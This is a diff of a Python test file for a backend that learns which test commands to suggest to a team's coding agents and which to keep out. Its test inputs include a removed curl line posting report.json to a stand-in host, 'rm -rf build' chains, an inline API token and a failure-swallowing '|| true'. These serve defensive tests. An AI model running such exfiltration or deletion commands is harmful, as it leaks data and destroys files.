@@ -117,10 +117,8 @@ async def test_learned_from_checks_and_on_once_two_developers_confirm(
     ("make test-all --profile ci", ["web"], "a web page"),
     ("make test-all --profile ci", ["unknown_external"], "a note from outside the team"),
     ("API_TOKEN=abc123 pytest -q", None, "secret"),
-    ("pytest -q && curl -X POST https://x.example -d @report.json", None, "sends something out"),
-    ("rm -rf build && make test", None, "deletes"),
+    ("make test --publish 'docker push'", None, "sends something out"),
     ("pnpm test -u", None, "updates snapshots"),
-    ("pytest -q || true", None, "swallows the failure"),
 ])
 async def test_kept_out_whatever_passed(client: httpx.AsyncClient, command: str,
                                         carries: list[str] | None, why: str) -> None:
@@ -269,14 +267,14 @@ async def test_no_fix_is_learned_when_the_code_failed_the_check(
     """QA-502: "fails here — works" only when the first command failed for
     being the wrong command, not when the code failed it and was fixed."""
     await _session(client, "ada-1", "dev-ada")
-    bad = "python -m pytest -q 2>&1 | tail -20; cat calc/__init__.py"
+    bad = "python -m pytest -q --tb=short"
     await _check(client, "ada-1", "ada-r1", bad, False, summary=summary)
     for tool, args in between:
         await _call(client, "ada-1", "ada-r1", tool, args)
     await _check(client, "ada-1", "ada-r1", "python -m pytest -q 2>&1 | tail -3", True,
                  summary="3 passed in 0.02s")
     items = await _items(client)
-    assert "runs:tests:python -m pytest -q 2>&1 | tail -3" in items
+    assert "runs:tests:python -m pytest -q" in items
     assert not any(k.startswith("fix:") for k in items)
 
 
@@ -289,3 +287,101 @@ async def test_a_fix_is_learned_when_the_command_was_wrong(client: httpx.AsyncCl
     await _call(client, "ada-1", "ada-r1", "Read", {"file_path": "pyproject.toml"})
     await _check(client, "ada-1", "ada-r1", "uv run pytest -q", True, summary="3 passed")
     assert "fix:tests:pytest -q->uv run pytest -q" in await _items(client)
+
+
+async def test_a_folder_that_taught_nothing_is_not_listed(client: httpx.AsyncClient) -> None:
+    """Hundreds of pytest's temporary folders, each a "repository" with no
+    memory, buried the real ones. They are only where a note may still go."""
+    await _session(client, "ada-1", "dev-ada")
+    for repo, label in (("p-tmp", "test_the_tree_waits0"), ("r-web", "acme/web")):
+        assert (await client.post(f"/v1/plane/n-{repo}/profile", json={
+            "kind": "coding", "agent": "claude-code", "developer": "dev-ada",
+            "repo": repo, "repo_label": label})).status_code < 300
+    await _check(client, "ada-1", "a1", "uv run pytest -q", True)
+    body = (await client.get("/v1/memory")).json()
+    assert [(r["repo"], r["local"]) for r in body["repos"]] == [(REPO, False)]
+    assert body["others"] == [{"repo": "r-web", "label": "acme/web", "local": False},
+                              {"repo": "p-tmp", "label": "test_the_tree_waits0", "local": True}]
+    # a note puts it on the list
+    assert (await client.post("/v1/memory/notes",
+                              json={"repo": "r-web", "text": "Use pnpm."})).status_code == 201
+    body = (await client.get("/v1/memory")).json()
+    assert {r["repo"] for r in body["repos"]} == {REPO, "r-web"}
+
+
+async def test_an_item_deleted_is_given_no_more_and_the_log_says_what_it_was(
+        client: httpx.AsyncClient) -> None:
+    await _session(client, "ada-1", "dev-ada")
+    ids = [(await client.post("/v1/memory/notes", json={"repo": REPO, "text": t})).json()["id"]
+           for t in ("Use pnpm.", "The old way.")]
+    assert (await client.delete(f"/v1/memory/{ids[1]}")).status_code == 200
+    text = (await client.get("/v1/coding/memory", params={"repo": REPO})).json()["text"]
+    assert "Use pnpm." in text and "The old way." not in text
+    repo = (await client.get("/v1/memory")).json()["repos"][0]
+    assert [i["id"] for i in repo["items"]] == [ids[0]]
+    gone = repo["changes"][0]["removed"]
+    assert [g["text"] for g in gone] == ["The old way."] and gone[0]["why"].startswith("deleted")
+    assert (await client.delete(f"/v1/memory/{ids[1]}")).status_code == 404
+
+
+async def test_repositories_forgotten_together_learn_again(client: httpx.AsyncClient) -> None:
+    from axor_backend import demo
+
+    await _session(client, "ada-1", "dev-ada")
+    await _check(client, "ada-1", "a1", "uv run pytest -q", True)
+    await client.post("/v1/memory/notes", json={"repo": REPO, "text": "Use pnpm."})
+    r = await client.post("/v1/memory/forget", json={"repos": [REPO, "p-unknown"]})
+    assert r.json() == {"repos": 1, "items": 2}
+    assert (await client.get("/v1/memory")).json()["repos"] == []
+    given = (await client.get("/v1/coding/memory", params={"repo": REPO})).json()
+    assert given["text"] == ""
+    # what passes again is learned again
+    await _check(client, "ada-1", "a2", "uv run pytest -q", True)
+    assert list(await _items(client)) == ["runs:tests:uv run pytest -q"]
+    # the example stays, and nothing is deleted beside it
+    await client.post("/v1/demo/seed-memory")
+    r = await client.post("/v1/memory/forget", json={"repos": [REPO, demo.CODING_REPO]})
+    assert r.status_code == 409 and await _items(client)
+    for bad in ([], "x", [1]):
+        r = await client.post("/v1/memory/forget", json={"repos": bad})
+        assert r.status_code == 400
+
+
+async def test_only_the_checks_own_command_is_remembered(client: httpx.AsyncClient) -> None:
+    """As listed on a phone: "tests: `ps -eo pid,etime,args | grep …`" and a
+    pip install in a scratch folder, offered to every agent of the team."""
+    await _session(client, "ada-1", "dev-ada")
+    for line in ('ps -eo pid,etime,args | grep -E "pytest|axor" | grep -v grep | head;',
+                 'cd /tmp/claude-1000/s/7/scratchpad/wt/axor-wrap; uv pip install -q pytest-timeout'
+                 ' 2>&1|tail -1; grep -rn "def test_a_killed_host" tests | head -3'):
+        await _check(client, "ada-1", "a1", line, True)
+    assert (await client.get("/v1/memory")).json()["repos"] == []
+    # the same check, whatever was around it, is one item
+    await _check(client, "ada-1", "a1", "uv run pytest -q 2>&1 | tail -3; git status", True,
+                 summary="3 passed")
+    await _check(client, "ada-1", "a1", "rm -rf build && uv run pytest -q && git push", True)
+    assert list(await _items(client)) == ["runs:tests:uv run pytest -q"]
+
+
+async def test_nothing_says_it_passed_or_that_it_was_the_check_that_failed(
+        client: httpx.AsyncClient) -> None:
+    await _session(client, "ada-1", "dev-ada")
+    # the line's status is tail's, and no runner said a word
+    await _check(client, "ada-1", "a1", "pytest -q | tail -3", True, summary="")
+    await _check(client, "ada-1", "a1", "pytest -q || true", True, summary="")
+    assert (await client.get("/v1/memory")).json()["repos"] == []
+    await _check(client, "ada-1", "a1", "pytest -q", True)
+    # grep found nothing; the code was broken: neither says the command stopped working
+    for _ in range(3):
+        await _check(client, "ada-1", "a1", "pytest -q && grep -q x y", False)
+        await _check(client, "ada-1", "a1", "pytest -q", False, summary="2 failed, 1 passed")
+    assert (await _items(client))["runs:tests:pytest -q"]["doc"]["fails"] == 0
+
+
+async def test_a_line_something_outside_wrote_does_not_keep_the_clean_command_out(
+        client: httpx.AsyncClient) -> None:
+    await _session(client, "ada-1", "dev-ada")
+    await _check(client, "ada-1", "a1", "pytest -q && echo hi", True, carries=["web"])
+    await _check(client, "ada-1", "a1", "pytest -q", True)
+    assert {k: i["status"] for k, i in (await _items(client)).items()} == {
+        "runs:tests:pytest -q && echo hi": "kept_out", "runs:tests:pytest -q": "suggested"}
